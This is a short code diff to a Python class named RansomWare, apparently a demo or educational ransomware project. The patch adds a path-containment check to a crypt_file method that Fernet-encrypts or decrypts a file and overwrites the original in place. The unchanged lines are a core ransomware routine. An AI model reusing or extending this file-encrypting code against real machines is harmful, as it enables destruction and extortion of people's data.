@@ -92,7 +92,11 @@ class RansomWare:
 
     # [SYMMETRIC KEY] Fernet Encrypt/Decrypt file - file_path:str:absolute file path eg, C:/Folder/Folder/Folder/Filename.txt
     def crypt_file(self, file_path, encrypted=False):
-        with open(file_path, 'rb') as f:
+        base_real = os.path.realpath(self.localRoot)
+        target_real = os.path.realpath(file_path)
+        if os.path.commonpath([base_real, target_real]) != base_real:
+            raise Exception('Invalid file path')
+        with open(target_real, 'rb') as f:
             # Read data from file
             data = f.read()
             if not encrypted:
@@ -109,7 +113,7 @@ class RansomWare:
                 # Log file decrypted and print decrypted contents - [debugging]
                 print('> File decrpyted')
                 print(_data)
-        with open(file_path, 'wb') as fp:
+        with open(target_real, 'wb') as fp:
             # Write encrypted/decrypted data to file using same filename to overwrite original file
             fp.write(_data)
 
